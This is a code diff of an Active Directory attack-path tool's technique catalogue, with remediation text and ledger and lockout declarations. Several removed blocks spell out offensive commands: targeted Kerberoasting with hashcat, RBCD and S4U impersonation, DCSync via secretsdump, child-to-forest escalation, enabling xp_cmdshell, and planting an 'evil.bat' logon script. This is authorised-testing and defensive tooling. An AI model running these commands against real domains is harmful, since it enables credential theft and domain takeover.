-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {target_identity} --attr nTSecurityDescriptor\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/dacl"
-        ),
         "remediation": (
             "Enumerate the ACEs granting All-Extended-Rights over the object and remove any that is not a required administrator: (Get-Acl \"AD:{target_dn}\").Access | Where-Object { $_.ActiveDirectoryRights -match 'ExtendedRight' -and $_.ObjectType -eq '00000000-0000-0000-0000-000000000000' }.",
             'Revoke the over-broad ACE with dsacls (dsacls "{target_dn}" /R "{source_identity}") and replace it, where a delegation is genuinely needed, with the single specific extended right required (e.g. only Reset Password) rather than the whole set.',
@@ -7145,32 +6409,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "exposed by an over-broad WriteProperty ACE on the account object. It is "
             "sometimes called 'targeted Kerberoasting' because the attacker chooses "
             "the victim rather than relying on whoever already has an SPN."
-        ),
-        "manual": (
-            "# Add an SPN to the target, then roast it, then clean up:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "set object {target_identity} servicePrincipalName -v 'fake/svc'\n"
-            "impacket-GetUserSPNs {domain}/<user>:<password> -dc-ip {dc_ip} "
-            "-request-user {target_identity} -outputfile roast.txt\n"
-            "hashcat -m 13100 roast.txt wordlist.txt\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "set object {target_identity} servicePrincipalName -v ''"
-        ),
-        "verify_windows": (
-            "List which principals can WRITE the servicePrincipalName property of "
-            "the target account:\n"
-            '(Get-Acl "AD:$((Get-ADUser {target_identity}).DistinguishedName)").Access |\n'
-            "  Where-Object { $_.ActiveDirectoryRights -match 'WriteProperty' -and\n"
-            "    ($_.ObjectType -eq 'f3a64788-5306-11d1-a9c5-0000f80367c1' -or\n"
-            "     $_.ObjectType -eq '00000000-0000-0000-0000-000000000000') } |\n"
-            "  Select-Object IdentityReference, ActiveDirectoryRights"
-        ),
-        "verify_linux": (
-            "Read-only ACL analysis of who can write the SPN of the target "
-            "account:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {target_identity} --attr nTSecurityDescriptor\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/dacl/targeted-kerberoasting"
         ),
         "remediation": (
             "Enumerate who can write the servicePrincipalName attribute of the account and remove non-administrative principals: (Get-Acl \"AD:{target_dn}\").Access | Where-Object { $_.ActiveDirectoryRights -match 'WriteProperty' -and $_.ObjectType -eq 'f3a64788-5306-11d1-a9c5-0000f80367c1' }.",
@@ -7203,30 +6441,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "delegate; RBCD via an already-owned computer works even when "
             "MachineAccountQuota is exhausted."
         ),
-        "manual": (
-            "# Point the target computer's RBCD attribute at a controlled account,\n"
-            "# then impersonate a privileged user to a service on the target:\n"
-            "impacket-rbcd -delegate-from 'ATTACKER$' -delegate-to '{target_identity}' "
-            "-action write {domain}/<user>:<password>\n"
-            "impacket-getST -spn cifs/{target_hostname} -impersonate Administrator "
-            "-dc-ip {dc_ip} {domain}/'ATTACKER$':<machine_pass>"
-        ),
-        "verify_windows": (
-            "List who can write the account-restrictions property set on the "
-            "computer object, and read the current RBCD attribute:\n"
-            '(Get-Acl "AD:$((Get-ADComputer {target_identity}).DistinguishedName)").Access |\n'
-            "  Where-Object { $_.ObjectType -eq "
-            "'4c164200-20c0-11d0-a768-00aa006e0529' }\n"
-            "Get-ADComputer {target_identity} -Properties "
-            "msDS-AllowedToActOnBehalfOfOtherIdentity"
-        ),
-        "verify_linux": (
-            "Read-only ACL analysis of who can write account restrictions on the "
-            "computer:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {target_identity} --attr nTSecurityDescriptor\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/kerberos/delegations/rbcd"
-        ),
         "remediation": (
             "Enumerate who can write the account-restrictions property set on the computer and remove non-administrative principals: (Get-Acl \"AD:{target_dn}\").Access | Where-Object { $_.ObjectType -eq '4c164200-20c0-11d0-a768-00aa006e0529' }.",
             "Read and, where unexpected, clear the RBCD attribute: Get-ADComputer {target_hostname} -Properties msDS-AllowedToActOnBehalfOfOtherIdentity then Set-ADComputer {target_hostname} -Clear msDS-AllowedToActOnBehalfOfOtherIdentity.",
@@ -7254,27 +6468,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "attacker being able to write the referenced script content to a path the "
             "workstation will read. The exposure comes from a write ACE on the user "
             "object combined with write access to a logon-script location."
-        ),
-        "manual": (
-            "# Set the target's logon script to a payload the workstation will run:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "set object {target_identity} scriptPath -v 'evil.bat'\n"
-            "#   (place evil.bat on \\\\{domain}\\NETLOGON, then wait for {target} to log on)"
-        ),
-        "verify_windows": (
-            "Read the target's current logon script and list who can WRITE the "
-            "scriptPath attribute:\n"
-            "Get-ADUser {target_identity} -Properties scriptPath | "
-            "Select-Object SamAccountName, scriptPath\n"
-            '(Get-Acl "AD:$((Get-ADUser {target_identity}).DistinguishedName)").Access |\n'
-            "  Where-Object { $_.ActiveDirectoryRights -match 'WriteProperty' } |\n"
-            "  Select-Object IdentityReference, ObjectType"
-        ),
-        "verify_linux": (
-            "Read-only lookup of the target's logon script and object ACL:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {target_identity} --attr scriptPath\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/dacl"
         ),
         "remediation": (
             "List who can write the scriptPath attribute of the user object and remove non-administrative principals: (Get-Acl \"AD:{target_dn}\").Access | Where-Object { $_.ActiveDirectoryRights -match 'WriteProperty' }.",
@@ -7335,27 +6528,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "is itself the finding. Remediation is membership hygiene, not patching a "
             "protocol."
         ),
-        "manual": (
-            "# Membership IS the control. Confirm and, if warranted, exercise it.\n"
-            "# List the privileged group's members (nested included):\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --groups 'Domain Admins'\n"
-            "#   As a member, control of the target follows directly (e.g. reset a\n"
-            "#   password, or DCSync the domain):\n"
-            "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}"
-        ),
-        "verify_windows": (
-            "List the effective (recursive) membership of the terminal privileged "
-            "group and confirm every member belongs there:\n"
-            "Get-ADGroupMember -Identity 'Domain Admins' -Recursive |\n"
-            "  Select-Object name, objectClass, distinguishedName\n"
-            "# Repeat for Enterprise Admins and BUILTIN\\Administrators."
-        ),
-        "verify_linux": (
-            "Read-only enumeration of the privileged group's membership over "
-            "LDAP:\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --groups 'Domain Admins'\n"
-            "# Reference: https://www.thehacker.recipes/ad/recon/bloodhound"
-        ),
         "remediation": (
             "Audit the recursive membership of every terminal privileged group and remove accounts that do not require standing membership: Get-ADGroupMember -Identity 'Domain Admins' -Recursive (repeat for Enterprise Admins, Schema Admins, and BUILTIN\\Administrators).",
             "Eliminate nested groups inside Tier-0 groups so a single lower-tier group cannot silently confer Domain Admin; privileged groups should contain only individually-vetted, dedicated admin accounts.",
@@ -7385,29 +6557,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "access to that host. This chains an attribute manipulation (SPN move) "
             "with a delegation the principal already legitimately holds, so it needs "
             "no password of the victim and no new delegation grant."
-        ),
-        "manual": (
-            "# Move the delegated SPN onto the target, then S4U to it as a privileged user:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "set object {target_identity} servicePrincipalName -v 'cifs/{target_hostname}'\n"
-            "impacket-getST -spn cifs/{target_hostname} -impersonate Administrator "
-            "-dc-ip {dc_ip} {domain}/<delegating-account>:<password>"
-        ),
-        "verify_windows": (
-            "Identify accounts configured for constrained delegation with protocol "
-            "transition (the SPN-jack prerequisite):\n"
-            "Get-ADObject -LDAPFilter "
-            "'(&(msDS-AllowedToDelegateTo=*)(userAccountControl:1.2.840.113556.1.4.803:=16777216))' "
-            "-Properties msDS-AllowedToDelegateTo, servicePrincipalName |\n"
-            "  Select-Object Name, msDS-AllowedToDelegateTo\n"
-            "# Confirm SPN uniqueness: a duplicate SPN is the jack:\n"
-            "setspn -Q cifs/{target_hostname}"
-        ),
-        "verify_linux": (
-            "Read-only enumeration of constrained-delegation-with-protocol-"
-            "transition accounts:\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --trusted-for-delegation\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/kerberos/delegations"
         ),
         "remediation": (
             "Enumerate accounts configured for constrained delegation with protocol transition and remove the flag where it is not required: Get-ADObject -LDAPFilter '(&(msDS-AllowedToDelegateTo=*)(userAccountControl:1.2.840.113556.1.4.803:=16777216))', then Set-ADAccountControl -Identity <account> -TrustedToAuthForDelegation $false.",
@@ -7439,27 +6588,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "that assumption. The prerequisites are control of the trusted forest, "
             "the delegation flag set on the trust, and the ability to coerce a "
             "trusting-forest DC to authenticate back."
-        ),
-        "manual": (
-            "# Coerce a trusting-forest DC to authenticate, capturing its forwardable\n"
-            "# TGT, then replicate the trusting forest with it:\n"
-            "impacket-getST -u2u -impersonate 'DC$@<trusting-domain>' "
-            "-spn 'host/<trusted-host>' -k -no-pass <trusted-domain>/<user>\n"
-            "impacket-secretsdump -k -no-pass -just-dc <trusting-domain>/'DC$'@<trusting-dc>"
-        ),
-        "verify_windows": (
-            "Inspect the forest trust for TGT-delegation (a trust with delegation "
-            "enabled is the exposure):\n"
-            "Get-ADTrust -Filter * |\n"
-            "  Select-Object Name, Direction, ForestTransitive, "
-            "TGTDelegation, SIDFilteringForestAware\n"
-            "# TGTDelegation = True on an inbound/bidirectional forest trust is the flag."
-        ),
-        "verify_linux": (
-            "Read-only enumeration of the forest trusts and their attributes:\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --query "
-            "'(objectClass=trustedDomain)' 'trustAttributes trustDirection'\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/trusts"
         ),
         "remediation": (
             "Audit every forest trust and disable TGT delegation where it is set: Get-ADTrust -Filter * | Select-Object Name, TGTDelegation, then Set-ADTrust -Identity <trust> -TGTDelegation $false so forwardable tickets no longer cross the trust boundary.",
@@ -7495,25 +6623,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
         # knows. The account is an administrator of that child domain, which
         # the reader supplies: the generic ``<user>`` slot was filled with the
         # step's source, here the domain object, and printed its DN as a user.
-        "manual": (
-            "# From a compromised child (krbtgt key in hand), forge an inter-realm\n"
-            "# ticket carrying the forest-root Enterprise Admins SID history, then\n"
-            "# replicate the forest root:\n"
-            "impacket-raiseChild {domain}/<child_domain_admin>:<password>"
-        ),
-        "verify_windows": (
-            "Confirm the forest topology and that intra-forest trusts do not (and "
-            "structurally cannot) SID-filter: every child is inside the boundary:\n"
-            "Get-ADForest | Select-Object Name, RootDomain, Domains\n"
-            "Get-ADTrust -Filter 'IntraForest -eq $true' |\n"
-            "  Select-Object Name, Direction, SIDFilteringForestAware"
-        ),
-        "verify_linux": (
-            "Read-only enumeration of the forest's domains and trusts:\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --query "
-            "'(objectClass=trustedDomain)' 'name trustAttributes'\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/trusts"
-        ),
         "remediation": (
             "Administer every child domain to the same Tier-0 standard as the forest root: the forest, not the domain, is the security boundary, so a child-domain compromise is a forest compromise; there is no ACL or trust setting that separates them.",
             "After any suspected child-domain compromise, reset the child domain's krbtgt password twice and treat the forest root as potentially compromised: rotate forest-root Tier-0 credentials and the root krbtgt as well.",
@@ -7544,31 +6653,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "prerequisite is sysadmin (or an equivalent code-exec foothold) on the "
             "SQL Server instance."
         ),
-        "manual": (
-            "# With MSSQL sysadmin, enable xp_cmdshell and confirm command execution\n"
-            "# as the service account, then run the token-theft escalation to SYSTEM:\n"
-            "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth\n"
-            "#   SQL> EXEC sp_configure 'show advanced options',1; RECONFIGURE;\n"
-            "#   SQL> EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;\n"
-            "#   SQL> EXEC xp_cmdshell 'whoami';   -- runs as the SQL service account"
-        ),
-        "verify_windows": (
-            "Identify the SQL Server service account and confirm sysadmins on the "
-            "instance (the escalation prerequisite):\n"
-            "Get-CimInstance Win32_Service -ComputerName {target_hostname} |\n"
-            "  Where-Object { $_.Name -like 'MSSQL*' } |\n"
-            "  Select-Object Name, StartName\n"
-            "# In SQL: SELECT p.name FROM sys.server_role_members r JOIN sys.server_principals p\n"
-            "#   ON r.member_principal_id = p.principal_id WHERE r.role_principal_id = \n"
-            "#   (SELECT principal_id FROM sys.server_principals WHERE name='sysadmin');"
-        ),
-        "verify_linux": (
-            "Read-only check of MSSQL access and privilege for the account (no "
-            "escalation run):\n"
-            "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
-            "-command \"SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin');\"\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/mssql"
-        ),
         "remediation": (
             "Run the SQL Server service under a low-privileged Group Managed Service Account, and keep xp_cmdshell disabled (EXEC sp_configure 'xp_cmdshell',0; RECONFIGURE;) so a sysadmin foothold cannot spawn OS commands as the service account in the first place.",
             "Restrict membership of the SQL sysadmin server role to the minimum: audit it (SELECT p.name FROM sys.server_role_members r JOIN sys.server_principals p ON r.member_principal_id = p.principal_id) and remove application/service logins that do not need it.",
@@ -7579,8 +6663,9 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
     "mssql_seimpersonate_escalation": {
         "short": (
             "{source} escalates from MSSQL sysadmin on {target} to NT AUTHORITY\\"
-            "SYSTEM by abusing the SQL service account's SeImpersonatePrivilege via "
-            "an in-memory CLR potato chain."
+            "SYSTEM by abusing the SQL service account's SeImpersonatePrivilege. Code "
+            "loaded into SQL Server's memory obtains a SYSTEM token, which the service "
+            "account is then allowed to assume."
         ),
         "long": (
             "The SQL Server service account runs with SeImpersonatePrivilege by "
@@ -7598,34 +6683,10 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "it has been removed). The prerequisite is sysadmin on the SQL Server "
             "instance."
         ),
-        "manual": (
-            "# With MSSQL sysadmin, confirm command execution as the SQL service\n"
-            "# account (which holds SeImpersonatePrivilege), then run the potato chain:\n"
-            "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth\n"
-            "#   SQL> EXEC sp_configure 'show advanced options',1; RECONFIGURE;\n"
-            "#   SQL> EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;\n"
-            "#   SQL> EXEC xp_cmdshell 'whoami /priv';   -- shows SeImpersonatePrivilege Enabled"
-        ),
-        "verify_windows": (
-            "Confirm the SQL service account holds SeImpersonatePrivilege (the "
-            "escalation prerequisite):\n"
-            "Get-CimInstance Win32_Service -ComputerName {target_hostname} |\n"
-            "  Where-Object { $_.Name -like 'MSSQL*' } |\n"
-            "  Select-Object Name, StartName\n"
-            "# On the host, as/for that service account: whoami /priv | findstr "
-            "SeImpersonatePrivilege"
-        ),
-        "verify_linux": (
-            "Read-only check of MSSQL sysadmin membership for the account (no "
-            "escalation run):\n"
-            "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
-            "-command \"SELECT IS_SRVROLEMEMBER('sysadmin');\"\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/mssql"
-        ),
         "remediation": (
-            "Run the SQL Server service under a low-privileged Group Managed Service Account and, where the workload allows, remove SeImpersonatePrivilege from that account via the 'Impersonate a client after authentication' user-right GPO so the potato escalation has nothing to abuse.",
-            "Keep xp_cmdshell and CLR integration disabled unless explicitly required (EXEC sp_configure 'xp_cmdshell',0; EXEC sp_configure 'clr enabled',0; RECONFIGURE;) so a sysadmin foothold cannot load an in-memory assembly or spawn OS commands.",
-            "Minimise SQL sysadmin membership (audit sys.server_role_members) and keep the database host fully patched so the local coercion primitives the potato chain relies on are closed.",
+            "Close the way in first: keep SQL sysadmin membership to the minimum (audit sys.server_role_members), revoke EXECUTE on xp_cmdshell in the master database from every login that does not administer the server, and remove the xp_cmdshell proxy credential where it is not needed (EXEC sp_xp_cmdshell_proxy_account NULL;).",
+            "Keep xp_cmdshell and CLR integration disabled unless explicitly required (EXEC sp_configure 'xp_cmdshell',0; EXEC sp_configure 'clr enabled',0; RECONFIGURE;) so an account that reaches the server cannot spawn operating-system commands or load an in-memory assembly.",
+            "Removing SeImpersonatePrivilege from the SQL Server service account does not close this path on its own: the service's stored logon token can still be recovered to reach SYSTEM. Run the service under a low-privileged Group Managed Service Account with an isolated logon session, and keep the database host fully patched so the local coercion primitives are closed.",
             "Monitor Event IDs 4688 (process creation under the SQL service account) and 7045, and SQL error-log entries for CLR/xp_cmdshell configuration changes, which indicate the escalation being staged.",
         ),
     },
@@ -7651,30 +6712,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "a protocol bug: the fix is to remove one of the two conditions. The "
             "prerequisite is db_owner (or equivalent) in a database that meets both "
             "conditions."
-        ),
-        "manual": (
-            "# In a TRUSTWORTHY db owned by a sysadmin, impersonate dbo to gain\n"
-            "# effective server sysadmin, then enable command execution:\n"
-            "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth\n"
-            "#   SQL> USE <trustworthy_db>; EXECUTE AS USER = 'dbo';\n"
-            "#   SQL> SELECT IS_SRVROLEMEMBER('sysadmin');   -- returns 1\n"
-            "#   SQL> EXEC sp_addsrvrolemember '<your_login>','sysadmin';"
-        ),
-        "verify_windows": (
-            "Find databases that are both TRUSTWORTHY and owned by a sysadmin login: "
-            "the two conditions that create the escalation:\n"
-            'Invoke-Sqlcmd -ServerInstance {target_hostname} -Query "SELECT d.name, '
-            "d.is_trustworthy_on, sp.name AS owner FROM sys.databases d JOIN "
-            "sys.server_principals sp ON d.owner_sid = sp.sid WHERE "
-            "d.is_trustworthy_on = 1 AND IS_SRVROLEMEMBER('sysadmin', sp.name) = 1;\""
-        ),
-        "verify_linux": (
-            "Read-only query for TRUSTWORTHY databases owned by a sysadmin (no "
-            "escalation performed):\n"
-            "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
-            '-command "SELECT name, is_trustworthy_on FROM sys.databases WHERE '
-            'is_trustworthy_on = 1;"\n'
-            "# Reference: https://www.thehacker.recipes/ad/movement/mssql"
         ),
         "remediation": (
             "Turn off TRUSTWORTHY on every database that does not strictly require it (ALTER DATABASE <db> SET TRUSTWORTHY OFF;): this alone breaks the escalation, and most databases never need it.",
@@ -7704,32 +6741,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "(SeImpersonate potato, token theft, TRUSTWORTHY-db abuse) all start from "
             "this foothold. The prerequisite is a sysadmin login on the SQL Server "
             "instance."
-        ),
-        "manual": (
-            "# Confirm sysadmin, then enable and use xp_cmdshell for OS execution:\n"
-            "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth\n"
-            "#   SQL> SELECT IS_SRVROLEMEMBER('sysadmin');   -- returns 1\n"
-            "#   SQL> EXEC sp_configure 'show advanced options',1; RECONFIGURE;\n"
-            "#   SQL> EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;\n"
-            "#   SQL> EXEC xp_cmdshell 'whoami';"
-        ),
-        "verify_windows": (
-            "List the members of the SQL sysadmin server role and the Windows "
-            "principals mapped to sysadmin logins:\n"
-            'Invoke-Sqlcmd -ServerInstance {target_hostname} -Query "SELECT p.name, p.type_desc '
-            "FROM sys.server_role_members r JOIN sys.server_principals p ON "
-            "r.member_principal_id = p.principal_id WHERE r.role_principal_id = "
-            "SUSER_ID('sysadmin');\"\n"
-            "# Confirm xp_cmdshell state:\n"
-            'Invoke-Sqlcmd -ServerInstance {target_hostname} -Query "SELECT name, value_in_use '
-            "FROM sys.configurations WHERE name = 'xp_cmdshell';\""
-        ),
-        "verify_linux": (
-            "Read-only check of whether the account is a SQL sysadmin (no command "
-            "run):\n"
-            "impacket-mssqlclient -k {domain}/<user>@{target_hostname} -windows-auth "
-            "-command \"SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin');\"\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/mssql"
         ),
         "remediation": (
             "Audit the SQL sysadmin server role and remove every principal that does not require it, especially application logins, Windows groups, and any BUILTIN\\Administrators mapping: SELECT p.name FROM sys.server_role_members r JOIN sys.server_principals p ON r.member_principal_id = p.principal_id WHERE r.role_principal_id = SUSER_ID('sysadmin');.",
@@ -7898,6 +6909,11 @@ _ENVIRONMENT_CHANGE_DECLARATIONS: dict[str, tuple[str, ...]] = {
     "useraspass": (),
     "gpppassword": (),
     "userdescription": (),
+    # A credential found in a share file or a host file is a READ; inside a route
+    # the step reuses the held credential or verifies the stored one by signing
+    # in. Nothing is written to the directory or to a host.
+    "passwordinshare": (),
+    "passwordinfile": (),
     # ── Kerberos. Roasting reads: ``kerberoast`` filters on accounts that
     # ALREADY hold an SPN and never adds or moves one; AS-REP roasting requests
     # a ticket; the key-list service parses a KERB-KEY-LIST-REQ reply. The RODC
@@ -7969,6 +6985,27 @@ _ENVIRONMENT_CHANGE_DECLARATIONS: dict[str, tuple[str, ...]] = {
         "user_created",
         "group_membership_added",
     ),
+    # GPOImmediateTask plants an item-targeted Immediate Scheduled Task on the
+    # writable GPO (a SYSVOL directory + file, the gpt.ini version bump and the
+    # GPO's LDAP versionNumber bump), and its payload creates a local
+    # administrator on the one targeted computer at that computer's next policy
+    # refresh. The four GPO artefacts at the plant site are ledgered
+    # (gpo_immediate_task_service); the scheduled task, the account and its local
+    # Administrators membership are the task's effects on the target at its next
+    # gpupdate (4698 then 4720/4732), confirmed and then reverted through the
+    # cleanup account. The cleanup account reverts each
+    # after a confirming re-read, or leaves it manual_required. The plant is
+    # ledgered before the bounded wait, so a crash between plant and revert
+    # still leaves an entry the final revert pass can undo.
+    "gpoimmediatetask": (
+        "gpo_sysvol_dir_created",
+        "gpo_sysvol_file_created",
+        "gpo_gpt_ini_modified",
+        "gpo_ldap_attribute_modified",
+        "scheduled_task_created",
+        "user_created",
+        "group_membership_added",
+    ),
     # WriteLogonScript stages a .bat on NETLOGON/SYSVOL and overwrites the
     # target user's scriptPath; the script resets another user's password when
     # that user next logs on.
@@ -7991,9 +7028,10 @@ _ENVIRONMENT_CHANGE_DECLARATIONS: dict[str, tuple[str, ...]] = {
     # under the target's temp directory, both disclosed to the change ledger at
     # the write site (services/pivot_service.py).
     "canpsremote": ("file_uploaded", "file_written"),
-    # CanRDP: the probe is a handshake and the follow-up launches a LOCAL
-    # client. Windows creating a profile on an interactive logon is the OS's
-    # own side effect, not a write ADscan makes.
+    # CanRDP: no ledger write; the follow-up launches a LOCAL client. The check
+    # itself is a full Remote Desktop sign-in, which makes Windows create the
+    # account's user profile on the host: that residue is declared on the check
+    # (check_registry_builder.HOST_SIGN_IN_RESIDUE), not as a ledger kind.
     "canrdp": (),
     # SQLAccess / SQLAdmin: verification is read-only; the post-auth workflow
     # flips xp_cmdshell and the takeover creates a database/host admin account.
@@ -8006,7 +7044,10 @@ _ENVIRONMENT_CHANGE_DECLARATIONS: dict[str, tuple[str, ...]] = {
     "writeshare": (),
     "guestsession": (),
     # AllowedToDelegate: S4U2Self + S4U2Proxy; the ccache lands in the
-    # operator's workspace. No LDAP modify.
+    # operator's workspace. No LDAP modify. The Kerberos-only variant (no
+    # protocol transition) writes the directory and is its own check,
+    # ``module:kerberos_only_constrained_delegation`` (scan_phases), so this
+    # read-only declaration stays true and the step keeps its placement.
     "allowedtodelegate": (),
     # AllowedToAct is the INBOUND RBCD consumer: it exploits an attribute the
     # client already set and mints a ticket. It does NOT create a machine
@@ -8025,6 +7066,9 @@ _ENVIRONMENT_CHANGE_DECLARATIONS: dict[str, tuple[str, ...]] = {
         "mssql_clr_config_changed",
         "mssql_postex_account",
         "mssql_admin_account_created",
+        # Promoting an account the session already controls (no account is
+        # minted) adds it to Domain Admins or the local Administrators group.
+        "group_membership_added",
     ),
     "mssql_token_theft_escalation": ("mssql_clr_assembly_loaded",),
 }
@@ -8072,6 +7116,7 @@ REQUIRED_RIGHT_TRUSTED_FOREST_COMPROMISED = "trusted_forest_compromised"
 REQUIRED_RIGHT_KEY_CREDENTIAL_PRIVATE_KEY = "key_credential_private_key"
 REQUIRED_RIGHT_SQL_LOGIN = "sql_login"
 REQUIRED_RIGHT_SQL_SYSADMIN = "sql_sysadmin"
+REQUIRED_RIGHT_WRITABLE_GPO = "writable_gpo"
 #: Every sentinel value (never a directory right name); safeguard_profile words each.
 REQUIRED_RIGHT_SENTINELS: frozenset[str] = frozenset(
     {
@@ -8108,6 +7153,7 @@ REQUIRED_RIGHT_SENTINELS: frozenset[str] = frozenset(
         "share_read",
         "share_full_control",
         "captured_netntlmv1",
+        "writable_gpo",
     }
 )
 REQUIRED_RIGHT_CA_HOST_ADMIN = "ca_host_admin"
@@ -8172,6 +7218,9 @@ _REQUIRED_TARGET_RIGHTS: dict[str, str] = {
     "adminto": REQUIRED_RIGHT_HOST_LOCAL_ADMIN,
     "hassession": REQUIRED_RIGHT_HOST_LOCAL_ADMIN,
     "scheduledtask": REQUIRED_RIGHT_HOST_LOCAL_ADMIN,
+    # GPOImmediateTask reaches the computer through a GPO that applies to it: the
+    # right is write access on that GPO, not any right on the computer.
+    "gpoimmediatetask": REQUIRED_RIGHT_WRITABLE_GPO,
     "canpsremote": REQUIRED_RIGHT_HOST_WINRM,
     "canrdp": REQUIRED_RIGHT_HOST_RDP,
     "dumplsa": REQUIRED_RIGHT_HOST_LOCAL_ADMIN,
@@ -8309,7 +7358,10 @@ _FAMILY_DECLARATIONS: dict[str, str] = {
         ),
         (
             "lateral_movement",
-            ("adminto", "canpsremote", "canrdp", "executedcom", "hassession", "scheduledtask"),
+            (
+                "adminto", "canpsremote", "canrdp", "executedcom", "gpoimmediatetask",
+                "hassession", "scheduledtask",
+            ),
         ),
         ("unauthenticated", ("guestsession", "ldapanonymousbind")),
         (
@@ -8396,6 +7448,9 @@ _LOCKOUT_DECLARATIONS: dict[str, tuple[str, str]] = {
     "blankpassword": ("bounded", "spray_eligibility"),
     "userdescription": ("bounded", "single_attempt_per_candidate"),
     "gpppassword": ("bounded", "single_attempt_per_candidate"),
+    # Same as the two above: at most one sign-in to verify the stored credential.
+    "passwordinshare": ("bounded", "single_attempt_per_candidate"),
+    "passwordinfile": ("bounded", "single_attempt_per_candidate"),
     "readshare": ("bounded", "single_attempt_per_candidate"),
     "kerberoasting": ("none", ""),
     "asreproasting": ("none", ""),
@@ -8419,7 +7474,8 @@ _LOCKOUT_DECLARATIONS: dict[str, tuple[str, str]] = {
             "dnsadminabuse", "dumplsa", "dumplsass", "dumpsam",
             "extractrodckrbtgtsecret", "forcechangepassword",
             "forgerodcgoldenticket", "fullcontrolshare", "genericall",
-            "genericwrite", "guestsession", "hassession", "hasshadowcredentials",
+            "genericwrite", "gpoimmediatetask", "guestsession", "hassession",
+            "hasshadowcredentials",
             "kerberoskeylist", "mssql_impersonate_login", "mssql_ntlmv2_theft",
             "mssql_openrowset_bulk_read", "mssql_seimpersonate_escalation",
             "mssql_token_theft_escalation", "mssql_trustworthy_db_escalation",
@@ -8446,6 +7502,14 @@ _SERVICE_INTERFERENCE_DECLARATIONS: dict[str, str] = {
     "ntlmv1relayrbcd": "transient",
     "ntlmv1relayshadowcreds": "transient",
     "mssql_ntlmv2_theft": "transient",
+    # GPOImmediateTask can FORCE the target's Group Policy refresh (the Invoke-GPUpdate
+    # equivalent) when the policy's ``force_gpo_refresh`` setting allows it, and a
+    # forced ``gpupdate /force`` applies ALL pending Group Policy on that computer,
+    # a transient service interference. Forcing is off for Production-sensitive.
+    # (Kept on the GPOImmediateTask relation on purpose: dev-gpo-policy-rule is adding a
+    # ``grouppolicyabuse`` technique for reversibility metadata; this interference
+    # declaration must carry over to it at merge.)
+    "gpoimmediatetask": "transient",
     **{
         _rel: "none"
         for _rel in (
@@ -8456,7 +7520,9 @@ _SERVICE_INTERFERENCE_DECLARATIONS: dict[str, str] = {
             "dcsync", "dnsadminabuse", "dumpdpapi", "dumplsa", "dumplsass",
             "dumpsam", "extractrodckrbtgtsecret", "forcechangepassword",
             "forgerodcgoldenticket", "fullcontrolshare", "genericall",
-            "genericwrite", "gpppassword", "guestsession", "hassession",
+            "genericwrite", "gpppassword", "guestsession",
+            "passwordinfile", "passwordinshare",
+            "hassession",
             "hasshadowcredentials", "kerberoasting", "kerberoskeylist",
             "mssql_impersonate_login", "mssql_openrowset_bulk_read",
             "mssql_seimpersonate_escalation", "mssql_token_theft_escalation",
@@ -8663,6 +7729,46 @@ _VERIFICATION_OVERLAYS: dict[str, dict[str, Any]] = {
             ),
         ),
         "references": (_recipe("Kerberoast", "ad/movement/kerberos/kerberoast"),),
+    },
+    "poisoncapturentlmv2crack": {
+        "verify": (
+            _vw(
+                "Read whether LLMNR is turned off on the computer {target} signs in from. "
+                "No value, or 1, means the computer still asks the local network for names "
+                "DNS cannot resolve.",
+                "Get-ItemProperty -Path "
+                "'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows NT\\DNSClient' "
+                "-Name EnableMulticast -ErrorAction SilentlyContinue",
+            ),
+            _vw(
